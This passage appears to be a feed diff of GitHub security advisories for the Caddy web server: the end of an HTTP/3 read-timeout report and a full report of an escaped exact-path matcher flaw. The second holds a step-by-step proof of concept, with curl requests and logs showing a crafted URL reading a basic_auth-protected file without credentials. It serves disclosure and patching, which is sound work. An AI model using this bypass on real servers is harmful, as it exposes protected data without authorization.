+  and `idle` all set to 5s, the HTTP/3 upstream was still held **30.02 s** for a 30-second&#13;
+  trickle. That config is shipped as `Caddyfile.all-timeouts`, with the transcript in&#13;
+  `evidence/curl.all_timeouts.h3.log` and `evidence/backend.all_timeouts.log`. `idle`&#13;
+  cannot help by design — on `http3.Server` it is the QUIC connection idle timeout, and a&#13;
+  client sending a byte every 2 seconds is never idle.&#13;
+&#13;
+## Cause&#13;
+&#13;
+`ReadTimeout` and `ReadHeaderTimeout` are set only on `net/http.Server` —&#13;
+`modules/caddyhttp/app.go:455`:&#13;
+&#13;
+```go&#13;
+srv.server = &amp;http.Server{&#13;
+    ReadTimeout:       time.Duration(srv.ReadTimeout),&#13;
+    ReadHeaderTimeout: time.Duration(srv.ReadHeaderTimeout),&#13;
+    WriteTimeout:      time.Duration(srv.WriteTimeout),&#13;
+    IdleTimeout:       time.Duration(srv.IdleTimeout),&#13;
+    MaxHeaderBytes:    srv.MaxHeaderBytes,&#13;
+```&#13;
+&#13;
+The HTTP/3 server is built separately — `modules/caddyhttp/server.go:684`:&#13;
+&#13;
+```go&#13;
+s.h3server = &amp;http3.Server{&#13;
+    Handler:        s,&#13;
+    TLSConfig:      tlsCfg,&#13;
+    MaxHeaderBytes: s.MaxHeaderBytes,&#13;
+    QUICConfig: &amp;quic.Config{...},&#13;
+    IdleTimeout: time.Duration(s.IdleTimeout),&#13;
+}&#13;
+```&#13;
+&#13;
+`MaxHeaderBytes` and `IdleTimeout` are carried across; the two read timeouts are not.&#13;
+&#13;
+It cannot be fixed by passing the field through: quic-go **v0.59.1**, which v2.11.4 pins,&#13;
+exposes no read deadline on `http3.Server` at all (`Addr`, `Port`, `TLSConfig`,&#13;
+`QUICConfig`, `Handler`, `EnableDatagrams`, `MaxHeaderBytes`, `AdditionalSettings`,&#13;
+`IdleTimeout`, `ConnContext`, `Logger`).&#13;
+&#13;
+## Suggested patch&#13;
+&#13;
+`patch/read_body_http3.patch` — 67 lines in `modules/caddyhttp/server.go`, generated&#13;
+against the `v2.11.4` tag.&#13;
+&#13;
+When `ReadTimeout` is set and the request is HTTP/3, it wraps `r.Body` in a reader that&#13;
+enforces the deadline. On expiry it closes the underlying body, which calls&#13;
+`str.CancelRead` inside `quic-go/http3` and unblocks a `Read` already waiting on the&#13;
+client — so a client that stops sending entirely is bounded too, not only one that&#13;
+trickles. `Read` then reports `os.ErrDeadlineExceeded` so the cause is a timeout rather&#13;
+than a client abort.&#13;
+&#13;
+Nothing changes for HTTP/1.1 or HTTP/2, and nothing changes when `ReadTimeout` is unset.&#13;
+&#13;
+**Verified, not just compiled.** Built from the `v2.11.4` tag with Go 1.26.2 and run&#13;
+against the same reproducer. `go test ./modules/caddyhttp/...` is green: of 21 packages, the 12&#13;
+that have tests all pass and 9 have none. No failures.&#13;
+&#13;
+Upstream connection lifetime, which is the measurement throughout:&#13;
+&#13;
+| | HTTP/1.1 | HTTP/3 |&#13;
+|---|---|---|&#13;
+| stock v2.11.4 | closed after **5.00 s** | held for the whole request |&#13;
+| patched | closed after **5.00 s** | closed after **5.00 s** |&#13;
+&#13;
+Ten runs of the patched HTTP/3 path: **10/10 upstream closed at 5.00 s, 10/10 client&#13;
+received `504`.** So the patched path does not inherit the status-code wobble described&#13;
+above — `os.ErrDeadlineExceeded` satisfies `net.Error` with `Timeout() == true`, which&#13;
+your `statusError` maps to `504` by construction. It is, incidentally, more deterministic&#13;
+than the existing HTTP/1.1 path.&#13;
+&#13;
+I make no claim that this is the design you would choose — you may prefer to enforce it&#13;
+closer to the listener, or to give HTTP/3 its own setting rather than reusing&#13;
+`ReadTimeout`. Treat it as a working demonstration of the fix rather than a proposal&#13;
+about API coding.&#13;
+&#13;
+If you would rather this were a public issue and a PR than a security advisory, say so&#13;
+and I will move it. I have no attachment to it being classified as a vulnerability, and&#13;
+I would rather it get fixed than get a CVE.&#13;
+&#13;
+## Impact&#13;
+&#13;
+Each held request occupies a Caddy goroutine and, in a reverse-proxy configuration, one&#13;
+upstream connection for as long as the client chooses, at negligible cost to the client.&#13;
+Backends with bounded connection pools are the practical pressure point.&#13;
+&#13;
+I have **not** measured a concurrency ceiling on Caddy itself, so I am not going to&#13;
+assert one. If that number matters to your assessment, tell me and I will measure it.&#13;
+&#13;
+## Disclosure&#13;
+&#13;
+Bishop Fox operates a 90-day disclosure policy, starting the day this is submitted, with&#13;
+extensions where a fix is in progress. Your policy states no embargo expectation, so&#13;
+tell me what you would prefer and I will work to it. I would prefer not to release the HTTP/3 toolkit into an unpatched ecosystem.&#13;
+&#13;
+## Environment&#13;
+&#13;
+- Caddy v2.11.4, official `caddy_2.11.4_linux_amd64.tar.gz`,&#13;
+  sha256 `527fbf917c39189a1e3b31d34fa955601680b2d5c8055d2a87b8b9588dec7bb9`&#13;
+- Kali GNU/Linux (WSL2), kernel 6.6.114.1&#13;
+- curl 8.19.0 with ngtcp2 1.21.0 / nghttp3 1.15.0&#13;
+- Go 1.26.2 (for the patched build)&#13;
+</description>
+      <guid isPermaLink="false">GHSA-vcm3-56cf-hwwg</guid>
+      <category>MEDIUM</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:29 +0000</pubDate>
+    </item>
+    <item>
+      <title>[MEDIUM] caddyserver/caddy — Caddy escaped exact path matcher overmatch allows authentication bypass</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-88g7-23pf-hgq3</link>
+      <description>CWE-863
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &gt;= 2.6.0, &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+# 1. Vulnerability description&#13;
+&#13;
+## Finding&#13;
+&#13;
+Caddy v2.11.4's escaped path matcher treats an exact path pattern as a prefix when the request path is longer than the pattern. In a supported Caddyfile routing configuration, an unauthenticated remote client can exploit this overmatch to select a public `handle` and bypass the `basic_auth` handler on the fallback route.&#13;
+&#13;
+The attacker needs network access but no privileges or user interaction. After finding a deployment with the affected routing pattern, exploitation requires one HTTP request. The demonstrated impact is a complete confidentiality loss for files reachable through the overmatched handler.&#13;
+&#13;
+## Affected component&#13;
+&#13;
+The affected code is `MatchPath.matchPatternWithEscapeSequence` in `modules/caddyhttp/matchers.go`. The downstream operation used to prove impact is `FileServer.ServeHTTP` in `modules/caddyhttp/fileserver/staticfiles.go`.&#13;
+&#13;
+## Root cause and attacker-controlled flow&#13;
+&#13;
+The input source is the request target supplied by an unauthenticated HTTP client. When a configured path pattern contains a percent escape, `MatchPath` compares it to `r.URL.EscapedPath()`. In v2.11.4, the loop stops as soon as either the pattern or request path is consumed. This is the exact v2.11.4 source excerpt from `modules/caddyhttp/matchers.go`, lines 545 through 564:&#13;
+&#13;
+```go&#13;
+func (MatchPath) matchPatternWithEscapeSequence(escapedPath, matchPath string) bool {&#13;
+	escapedPath = strings.ToLower(escapedPath)&#13;
+	// We would just compare the pattern against r.URL.Path,&#13;
+	// but the pattern contains %, indicating that we should&#13;
+	// compare at least some part of the path in raw/escaped&#13;
+	// space, not normalized space; so we build the string we&#13;
+	// will compare against by adding the normalized parts&#13;
+	// of the path, then switching to the escaped parts where&#13;
+	// the pattern hints to us wherever % is present.&#13;
+	var sb strings.Builder&#13;
+&#13;
+	// iterate the pattern and escaped path in lock-step;&#13;
+	// increment iPattern every time we consume a char from the pattern,&#13;
+	// increment iPath every time we consume a char from the path;&#13;
+	// iPattern and iPath are our cursors/iterator positions for each string&#13;
+	var iPattern, iPath int&#13;
+	for {&#13;
+		if iPattern &gt;= len(matchPath) || iPath &gt;= len(escapedPath) {&#13;
+			break&#13;
+		}&#13;
+```&#13;
+&#13;
+After the break, the function does not append unconsumed request bytes before calling `path.Match`. This is the exact v2.11.4 excerpt from lines 640 through 648:&#13;
+&#13;
+```go&#13;
+		iPattern++&#13;
+	}&#13;
+&#13;
+	// we can now treat rawpath globs (%*) as regular globs (*)&#13;
+	matchPath = strings.ReplaceAll(matchPath, "%*", "*")&#13;
+&#13;
+	// ignore error here because we can't handle it anyway&#13;
+	matches, _ := path.Match(matchPath, strings.ToLower(sb.String()))&#13;
+	return matches&#13;
+```&#13;
+&#13;
+For the configured exact pattern `/public%2fdocument`, the crafted path `/public%2fdocument-secret` leaves `-secret` unconsumed. Caddy compares `/public%2fdocument` to the truncated builder content `/public%2fdocument`, returns a match, and enters the public handler. The decoded `r.URL.Path` still contains the suffix. The file server therefore opens the protected file. The relevant exact v2.11.4 sink excerpt from `modules/caddyhttp/fileserver/staticfiles.go`, lines 295 through 308, is:&#13;
+&#13;
+```go&#13;
+	// remove any trailing `/` as it breaks fs.ValidPath() in the stdlib&#13;
+	filename := strings.TrimSuffix(caddyhttp.SanitizedPathJoin(root, r.URL.Path), "/")&#13;
+&#13;
+	if c := fsrv.logger.Check(zapcore.DebugLevel, "sanitized path join"); c != nil {&#13;
+		c.Write(&#13;
+			zap.String("site_root", root),&#13;
+			zap.String("fs", fsName),&#13;
+			zap.String("request_path", r.URL.Path),&#13;
+			zap.String("result", filename),&#13;
+		)&#13;
+	}&#13;
+&#13;
+	// get information about the file&#13;
+	info, err := fs.Stat(fileSystem, filename)&#13;
+```&#13;
+&#13;
+## Violated security boundary&#13;
+&#13;
+The documented path matcher semantics establish that path matching is exact by default and that a trailing `*` is required for prefix matching. The documented `handle` semantics establish mutually exclusive routing with a matcherless fallback. The documented `basic_auth` behavior establishes that requests without valid credentials receive `401 Unauthorized`. The test configuration follows those documented semantics: the exact public path is handled without authentication, and every other path falls back to Basic authentication.&#13;
+&#13;
+The crafted request crossed that boundary. It reached the public handler even though it had a longer path and no wildcard was configured. The file server then opened `/root/CVE/caddy-path-overmatch-test/site/public/document-secret`, and Caddy returned the protected marker with no `Authorization` header and an empty `user_id`.&#13;
+&#13;
+The security boundary does not rest on documentation silence. Caddy documents exact matching, wildcard behavior, mutually exclusive `handle` routing, and Basic authentication failures. I created both files as controlled fixtures before startup; the attacker supplied only a URL and needed no file-upload capability.&#13;
+&#13;
+## Dynamic confirmation&#13;
+&#13;
+I ran an unmodified Caddy v2.11.4 binary installed through the Go module manager. Four requests established the boundary and the bypass:&#13;
+&#13;
+1. `/public%2fdocument` without credentials returned the public file with `200 OK`.&#13;
+2. `/public/document-secret` without credentials reached the authentication fallback and returned `401 Unauthorized`.&#13;
+3. `/public/document-secret` with the controlled test credentials returned the protected marker with `200 OK`.&#13;
+4. `/public%2fdocument-secret` without credentials returned the same protected marker, the same `Etag`, and `200 OK`.&#13;
+&#13;
+The debug log for the fourth request shows URI `/public%2Fdocument-secret`, no `Authorization` header, empty `user_id`, filesystem path `/root/CVE/caddy-path-overmatch-test/site/public/document-secret`, and status `200`.&#13;
+&#13;
+## Patch and novelty check&#13;
+&#13;
+The public post-release commit [`08ad064160e0d29994a55db448be21a2f9f06734`](https://github.com/caddyserver/caddy/commit/08ad064160e0d29994a55db448be21a2f9f06734), associated with [pull request 7828](https://github.com/caddyserver/caddy/pull/7828), fixes this exact suffix-consumption defect by appending the remaining request path before `path.Match`:&#13;
+&#13;
+```go&#13;
+	// if the pattern was fully consumed before the path, the remaining path&#13;
+	// bytes still have to be part of the string we match against; otherwise a&#13;
+	// pattern with no trailing wildcard (e.g. "/foo%2fbar") would behave like a&#13;
+	// prefix match and incorrectly match longer paths (e.g. "/foo%2fbarbaz").&#13;
+	// the pattern has no more escape hints here, so compare in normalised space.&#13;
+	if iPath &lt; len(escapedPath) {&#13;
+		remaining := escapedPath[iPath:]&#13;
+		if unescaped, err := url.PathUnescape(remaining); err == nil {&#13;
+			sb.WriteString(unescaped)&#13;
+		} else {&#13;
+			sb.WriteString(remaining)&#13;
+		}&#13;
+	}&#13;
+```&#13;
+&#13;
+I checked the project's current security advisory list and authoritative CVE material before reporting. I found no project advisory or CVE covering this ignored-suffix root cause. [GHSA-g7pc-pc7g-h8jh](https://github.com/caddyserver/caddy/security/advisories/GHSA-g7pc-pc7g-h8jh), assigned [CVE-2026-27587](https://nvd.nist.gov/vuln/detail/CVE-2026-27587), affects the same escaped-path branch but has a different root cause: missing case normalization in v2.10.2. Caddy v2.11.4 lowercases `escapedPath` at line 546, which fixes the earlier root cause. The present defect ignores a trailing portion of the request path. The advisory list contained no reference to "over-matching longer paths" or pull request 7828 when re-checked.&#13;
+&#13;
+## AI-use disclosure&#13;
+&#13;
+I used for report drafting and check the documentation to understand the behavior. However, I manually reviewed the documentation, ran every validation command, and checked each artifact included below against the observed output.&#13;
+&#13;
+# 2. Business impact&#13;
+&#13;
+An unauthenticated network attacker can read content that an operator placed behind an authentication fallback when all of these deployment conditions hold:&#13;
+&#13;
+- A public route uses an exact Caddy `path` matcher containing a percent escape.&#13;
+- The exact matcher has no trailing wildcard.&#13;
+- A longer protected resource shares the decoded prefix.&#13;
+- The public handler processes the original longer request path, as `file_server` does in the demonstrated configuration.&#13;
+&#13;
+This deployment pattern can occur when an operator exposes one public file or route whose name includes an escaped delimiter, then protects neighboring resources with a matcherless authentication fallback. Because the documentation defines the public matcher as exact, the operator would expect a longer name to enter the fallback handler.&#13;
+&#13;
+The demonstrated maximum impact is deterministic, unauthenticated disclosure of the complete protected file. The attacker needs no account, victim interaction, race, write access, compromised component, or disabled default security control. The request can be repeated and automated.&#13;
+&#13;
+The impact is limited to resources reachable through an overmatched handler under the stated configuration. &#13;
+&#13;
+# 3. Exploitation setup&#13;
+&#13;
+## Prerequisites&#13;
+&#13;
+- Linux `6.18.12+kali-cloud-amd64`, x86_64, as the tested operating system.&#13;
+- Go `go1.26.5 linux/amd64`.&#13;
+- Git `2.51.0` for source provenance and review.&#13;
+- curl `8.20.0`.&#13;
+- Caddy v2.11.4, installed in the steps below.&#13;
+&#13;
+## Step 1: Create local build and test directories&#13;
+&#13;
+```sh&#13;
+mkdir -p /root/CVE/.go-tmp /root/CVE/bin /root/CVE/caddy-path-overmatch-test/site/public /root/CVE/caddy-path-overmatch-test/xdg-config /root/CVE/caddy-path-overmatch-test/xdg-data&#13;
+```&#13;
+&#13;
+## Step 2: Install the exact released Caddy module&#13;
+&#13;
+```sh&#13;
+GOTMPDIR=/root/CVE/.go-tmp GOBIN=/root/CVE/bin go install github.com/caddyserver/caddy/v2/cmd/caddy@v2.11.4&#13;
+```&#13;
+&#13;
+The Go module manager downloaded the required legitimate dependencies from their expected module sources. Caddy source was not changed.&#13;
+&#13;
+## Step 3: Confirm binary provenance&#13;
+&#13;
+```sh&#13;
+go version -m /root/CVE/bin/caddy | sed -n '1,3p'&#13;
+```&#13;
+&#13;
+Observed output:&#13;
+&#13;
+```text&#13;
+/root/CVE/bin/caddy: go1.26.5&#13;
+	path	github.com/caddyserver/caddy/v2/cmd/caddy&#13;
+	mod	github.com/caddyserver/caddy/v2	v2.11.4&#13;
+```&#13;
+&#13;
+`caddy version` reports `unknown` for a binary produced by this `go install` invocation, so I used the embedded module metadata above to establish the exact version.&#13;
+&#13;
+## Step 4: Create the public control file&#13;
+&#13;
+```sh&#13;
+printf '%s\n' 'PUBLIC_CONTROL_FILE' &gt; /root/CVE/caddy-path-overmatch-test/site/public/document&#13;
+```&#13;
+&#13;
+## Step 5: Create the protected test file&#13;
+&#13;
+```sh&#13;
+printf '%s\n' 'PROTECTED_TEST_FILE_7f1cb21d-65de-43af-8a95-31d1f7098ea8' &gt; /root/CVE/caddy-path-overmatch-test/site/public/document-secret&#13;
+```&#13;
+&#13;
+Both files contain controlled test data. No real-user or production data is present.&#13;
+&#13;
+## Step 6: Create the minimal Caddyfile&#13;
+&#13;
+```sh&#13;
+tee /root/CVE/caddy-path-overmatch-test/Caddyfile &gt;/dev/null &lt;&lt;'EOF'&#13;
+{&#13;
+	admin 127.0.0.1:2999&#13;
+	auto_https off&#13;
+	debug&#13;
+	servers {&#13;
+		log_credentials&#13;
+	}&#13;
+}&#13;
+&#13;
+http://127.0.0.1:9080 {&#13;
+	root * /root/CVE/caddy-path-overmatch-test/site&#13;
+	log&#13;
+&#13;
+	@public path /public%2fdocument&#13;
+	handle @public {&#13;
+		file_server&#13;
+	}&#13;
+&#13;
+	handle {&#13;
+		basic_auth {&#13;
+			caddy-test-user $2a$14$c//7m0PL3hY.Kl.Hb6kwwOHCtPB2nIEd0ja8qMXkwoQx1WQ9vmNNq&#13;
+		}&#13;
+		file_server&#13;
+	}&#13;
+}&#13;
+EOF&#13;
+```&#13;
+&#13;
+The controlled username is `caddy-test-user`. The controlled plaintext password is `CaddyPathMatcherTestPassword2026!`. The bcrypt hash is `$2a$14$c//7m0PL3hY.Kl.Hb6kwwOHCtPB2nIEd0ja8qMXkwoQx1WQ9vmNNq`. `log_credentials` is enabled only so the debug evidence remains literal and unredacted. These credentials have no use outside this local test.&#13;
+&#13;
+## Step 7: Validate the configuration&#13;
+&#13;
+```sh&#13;
+/root/CVE/bin/caddy validate --config /root/CVE/caddy-path-overmatch-test/Caddyfile --adapter caddyfile&#13;
+```&#13;
+&#13;
+Observed complete output:&#13;
+&#13;
+```text&#13;
+{"level":"info","ts":1786334654.0759513,"msg":"using config from file","file":"/root/CVE/caddy-path-overmatch-test/Caddyfile"}&#13;
+{"level":"info","ts":1786334654.0772762,"msg":"adapted config to JSON","adapter":"caddyfile"}&#13;
+{"level":"info","ts":1786334654.0776558,"logger":"http.auto_https","msg":"automatic HTTPS is completely disabled for server","server_name":"srv0"}&#13;
+{"level":"debug","ts":1786334654.077664,"logger":"http.auto_https","msg":"all servers have automatic HTTPS disabled and no domains need certificates, skipping TLS automation setup"}&#13;
+{"level":"info","ts":1786334654.0778174,"logger":"tls.cache.maintenance","msg":"started background certificate maintenance","cache":"0x3d5049692a80"}&#13;
+{"level":"info","ts":1786334654.077844,"logger":"http","msg":"servers shutting down with eternal grace period"}&#13;
+Valid configuration&#13;
+{"level":"info","ts":1786334654.0779283,"logger":"tls.cache.maintenance","msg":"stopped background certificate maintenance","cache":"0x3d5049692a80"}&#13;
+```&#13;
+&#13;
+## Step 8: Start Caddy in terminal A&#13;
+&#13;
+```sh&#13;
+XDG_CONFIG_HOME=/root/CVE/caddy-path-overmatch-test/xdg-config XDG_DATA_HOME=/root/CVE/caddy-path-overmatch-test/xdg-data /root/CVE/bin/caddy run --config /root/CVE/caddy-path-overmatch-test/Caddyfile --adapter caddyfile&#13;
+```&#13;
+&#13;
+Leave terminal A running. The complete startup log from my final run appears in section 4. It shows the admin endpoint on `127.0.0.1:2999`, the HTTP loop on `[::]:9080`, and `serving initial configuration`.&#13;
+&#13;
+# 4. Proof of concept&#13;
+&#13;
+Run the following requests from terminal B while Caddy remains active in terminal A. `--path-as-is` prevents curl from normalizing the crafted request target. `--verbose` is the long form of `-v`.&#13;
+&#13;
+## Step 1: Confirm the exact public path&#13;
+&#13;
+```sh&#13;
+curl --silent --show-error --verbose --path-as-is --output /dev/stderr http://127.0.0.1:9080/public%2fdocument&#13;
+```&#13;
+&#13;
+Observed complete output:&#13;
+&#13;
+```text&#13;
+*   Trying 127.0.0.1:9080...&#13;
+* Established connection to 127.0.0.1 (127.0.0.1 port 9080) from 127.0.0.1 port 44008 &#13;
+* using HTTP/1.x&#13;
+&gt; GET /public%2Fdocument HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:9080&#13;
+&gt; User-Agent: curl/8.20.0&#13;
+&gt; Accept: */*&#13;
+&gt; &#13;
+* Request completely sent off&#13;
+&lt; HTTP/1.1 200 OK&#13;
+&lt; Accept-Ranges: bytes&#13;
+&lt; Content-Length: 20&#13;
+&lt; Etag: "dkkyl81qpts0k"&#13;
+&lt; Last-Modified: Mon, 10 Aug 2026 03:54:58 GMT&#13;
+&lt; Server: Caddy&#13;
+&lt; Vary: Accept-Encoding&#13;
+&lt; Date: Mon, 10 Aug 2026 04:04:36 GMT&#13;
+&lt; &#13;
+{ [20 bytes data]&#13;
+* Connection #0 to host 127.0.0.1:9080 left intact&#13;
+PUBLIC_CONTROL_FILE&#13;
+```&#13;
+&#13;
+## Step 2: Confirm that the ordinary protected path rejects an unauthenticated client&#13;
+&#13;
+```sh&#13;
+curl --silent --show-error --verbose --path-as-is --output /dev/stderr http://127.0.0.1:9080/public/document-secret&#13;
+```&#13;
+&#13;
+Observed complete output:&#13;
+&#13;
+```text&#13;
+*   Trying 127.0.0.1:9080...&#13;
+* Established connection to 127.0.0.1 (127.0.0.1 port 9080) from 127.0.0.1 port 44024 &#13;
+* using HTTP/1.x&#13;
+&gt; GET /public/document-secret HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:9080&#13;
+&gt; User-Agent: curl/8.20.0&#13;
+&gt; Accept: */*&#13;
+&gt; &#13;
+* Request completely sent off&#13;
+&lt; HTTP/1.1 401 Unauthorized&#13;
+&lt; Server: Caddy&#13;
+&lt; Www-Authenticate: Basic realm="restricted"&#13;
+&lt; Date: Mon, 10 Aug 2026 04:04:36 GMT&#13;
+&lt; Content-Length: 0&#13;
+&lt; &#13;
+* Connection #0 to host 127.0.0.1:9080 left intact&#13;
+```&#13;
+&#13;
+This control proves that the fallback authentication handler is active and correctly protects the ordinary decoded path.&#13;
+&#13;
+## Step 3: Confirm the protected file with the controlled credentials&#13;
+&#13;
+```sh&#13;
+curl --silent --show-error --verbose --path-as-is --output /dev/stderr --user 'caddy-test-user:CaddyPathMatcherTestPassword2026!' http://127.0.0.1:9080/public/document-secret&#13;
+```&#13;
+&#13;
+Observed complete output:&#13;
+&#13;
+```text&#13;
+*   Trying 127.0.0.1:9080...&#13;
+* Established connection to 127.0.0.1 (127.0.0.1 port 9080) from 127.0.0.1 port 44036 &#13;
+* using HTTP/1.x&#13;
+* Server auth using Basic with user 'caddy-test-user'&#13;
+&gt; GET /public/document-secret HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:9080&#13;
+&gt; Authorization: Basic Y2FkZHktdGVzdC11c2VyOkNhZGR5UGF0aE1hdGNoZXJUZXN0UGFzc3dvcmQyMDI2IQ==&#13;
+&gt; User-Agent: curl/8.20.0&#13;
+&gt; Accept: */*&#13;
+&gt; &#13;
+* Request completely sent off&#13;
+&lt; HTTP/1.1 200 OK&#13;
+&lt; Accept-Ranges: bytes&#13;
+&lt; Content-Length: 57&#13;
+&lt; Etag: "dkkyl81qpts01l"&#13;
+&lt; Last-Modified: Mon, 10 Aug 2026 03:54:58 GMT&#13;
+&lt; Server: Caddy&#13;
+&lt; Vary: Accept-Encoding&#13;
+&lt; Date: Mon, 10 Aug 2026 04:04:37 GMT&#13;
+&lt; &#13;
+{ [57 bytes data]&#13;
+* Connection #0 to host 127.0.0.1:9080 left intact&#13;
+PROTECTED_TEST_FILE_7f1cb21d-65de-43af-8a95-31d1f7098ea8&#13;
+```&#13;
+&#13;
+## Step 4: Exploit the escaped exact-path overmatch without credentials&#13;
+&#13;
+```sh&#13;
+curl --silent --show-error --verbose --path-as-is --output /dev/stderr http://127.0.0.1:9080/public%2fdocument-secret&#13;
+```&#13;
+&#13;
+Observed complete output:&#13;
+&#13;
+```text&#13;
+*   Trying 127.0.0.1:9080...&#13;
+* Established connection to 127.0.0.1 (127.0.0.1 port 9080) from 127.0.0.1 port 44046 &#13;
+* using HTTP/1.x&#13;
+&gt; GET /public%2Fdocument-secret HTTP/1.1&#13;
+&gt; Host: 127.0.0.1:9080&#13;
+&gt; User-Agent: curl/8.20.0&#13;
+&gt; Accept: */*&#13;
+&gt; &#13;
+* Request completely sent off&#13;
+&lt; HTTP/1.1 200 OK&#13;
+&lt; Accept-Ranges: bytes&#13;
+&lt; Content-Length: 57&#13;
+&lt; Etag: "dkkyl81qpts01l"&#13;
+&lt; Last-Modified: Mon, 10 Aug 2026 03:54:58 GMT&#13;
+&lt; Server: Caddy&#13;
+&lt; Vary: Accept-Encoding&#13;
+&lt; Date: Mon, 10 Aug 2026 04:04:37 GMT&#13;
+&lt; &#13;
+{ [57 bytes data]&#13;
+* Connection #0 to host 127.0.0.1:9080 left intact&#13;
+PROTECTED_TEST_FILE_7f1cb21d-65de-43af-8a95-31d1f7098ea8&#13;
+```&#13;
+&#13;
+The exploit sent no `Authorization` header but returned the same `Content-Length`, `Etag`, `Last-Modified`, and body as the authenticated control.&#13;
+&#13;
+## Step 5: Review the complete debug log&#13;
+&#13;
+The following is the complete literal log from terminal A for startup, all four requests, and shutdown. Tabs and all runtime identifiers are preserved.&#13;
+&#13;
+```text&#13;
+2026/08/10 04:04:24.705	info	maxprocs: Leaving GOMAXPROCS=2: CPU quota undefined&#13;
+2026/08/10 04:04:24.705	info	GOMEMLIMIT is updated	{"GOMEMLIMIT": 7498716364, "previous": 9223372036854775807}&#13;
+2026/08/10 04:04:24.705	info	using config from file	{"file": "/root/CVE/caddy-path-overmatch-test/Caddyfile"}&#13;
+2026/08/10 04:04:24.705	info	adapted config to JSON	{"adapter": "caddyfile"}&#13;
+2026/08/10 04:04:24.706	info	admin	admin endpoint started	{"address": "127.0.0.1:2999", "enforce_origin": false, "origins": ["//localhost:2999", "//[::1]:2999", "//127.0.0.1:2999"]}&#13;
+2026/08/10 04:04:24.706	info	http.auto_https	automatic HTTPS is completely disabled for server	{"server_name": "srv0"}&#13;
+2026/08/10 04:04:24.706	debug	http.auto_https	all servers have automatic HTTPS disabled and no domains need certificates, skipping TLS automation setup&#13;
+2026/08/10 04:04:24.706	info	tls.cache.maintenance	started background certificate maintenance	{"cache": "0x1eab2994e200"}&#13;
+2026/08/10 04:04:24.706	debug	http	starting server loop	{"address": "[::]:9080", "tls": false, "http3": false}&#13;
+2026/08/10 04:04:24.706	warn	http	HTTP/2 skipped because it requires TLS	{"network": "tcp", "addr": ":9080"}&#13;
+2026/08/10 04:04:24.706	warn	http	HTTP/3 skipped because it requires TLS	{"network": "tcp", "addr": ":9080"}&#13;
+2026/08/10 04:04:24.706	info	http.log	server running	{"name": "srv0", "protocols": ["h1", "h2", "h3"]}&#13;
+2026/08/10 04:04:24.706	debug	events	event	{"name": "started", "id": "f74ae052-7dc8-46b0-95b9-cf0fe4deb66e", "origin": "", "data": null}&#13;
+2026/08/10 04:04:24.706	info	autosaved config (load with --resume flag)	{"file": "/root/CVE/caddy-path-overmatch-test/xdg-config/caddy/autosave.json"}&#13;
+2026/08/10 04:04:24.706	info	serving initial configuration&#13;
+2026/08/10 04:04:24.707	info	tls	storage cleaning happened too recently; skipping for now	{"storage": "FileStorage:/root/CVE/caddy-path-overmatch-test/xdg-data/caddy", "instance": "9129e757-940e-4acd-96a3-0ae2ebc4bd9d", "try_again": "2026/08/11 04:04:24.707", "try_again_in": 86399.99999974}&#13;
+2026/08/10 04:04:24.707	info	tls	finished cleaning storage units&#13;
+2026/08/10 04:04:36.164	debug	http.handlers.file_server	sanitized path join	{"site_root": "/root/CVE/caddy-path-overmatch-test/site", "fs": "", "request_path": "/public/document", "result": "/root/CVE/caddy-path-overmatch-test/site/public/document"}&#13;
+2026/08/10 04:04:36.164	debug	http.handlers.file_server	opening file	{"filename": "/root/CVE/caddy-path-overmatch-test/site/public/document"}&#13;
+2026/08/10 04:04:36.166	info	http.log.access	handled request	{"request": {"remote_ip": "127.0.0.1", "remote_port": "44008", "client_ip": "127.0.0.1", "proto": "HTTP/1.1", "method": "GET", "host": "127.0.0.1:9080", "uri": "/public%2Fdocument", "headers": {"User-Agent": ["curl/8.20.0"], "Accept": ["*/*"]}}, "bytes_read": 0, "user_id": "", "duration": 0.002025842, "size": 20, "status": 200, "resp_headers": {"Content-Length": ["20"], "Server": ["Caddy"], "Vary": ["Accept-Encoding"], "Etag": ["\"dkkyl81qpts0k\""], "Content-Type": [], "Last-Modified": ["Mon, 10 Aug 2026 03:54:58 GMT"], "Accept-Ranges": ["bytes"]}}&#13;
+2026/08/10 04:04:36.259	debug	http.log.error	not authenticated	{"request": {"remote_ip": "127.0.0.1", "remote_port": "44024", "client_ip": "127.0.0.1", "proto": "HTTP/1.1", "method": "GET", "host": "127.0.0.1:9080", "uri": "/public/document-secret", "headers": {"User-Agent": ["curl/8.20.0"], "Accept": ["*/*"]}}, "duration": 0.00013568, "status": 401, "err_id": "jyyf07cpt", "err_trace": "caddyauth.Authentication.ServeHTTP (caddyauth.go:114)"}&#13;
+2026/08/10 04:04:36.259	info	http.log.access	handled request	{"request": {"remote_ip": "127.0.0.1", "remote_port": "44024", "client_ip": "127.0.0.1", "proto": "HTTP/1.1", "method": "GET", "host": "127.0.0.1:9080", "uri": "/public/document-secret", "headers": {"User-Agent": ["curl/8.20.0"], "Accept": ["*/*"]}}, "bytes_read": 0, "user_id": "", "duration": 0.00013568, "size": 0, "status": 401, "resp_headers": {"Server": ["Caddy"], "Www-Authenticate": ["Basic realm=\"restricted\""]}}&#13;
+2026/08/10 04:04:37.326	debug	http.handlers.file_server	sanitized path join	{"site_root": "/root/CVE/caddy-path-overmatch-test/site", "fs": "", "request_path": "/public/document-secret", "result": "/root/CVE/caddy-path-overmatch-test/site/public/document-secret"}&#13;
+2026/08/10 04:04:37.326	debug	http.handlers.file_server	opening file	{"filename": "/root/CVE/caddy-path-overmatch-test/site/public/document-secret"}&#13;
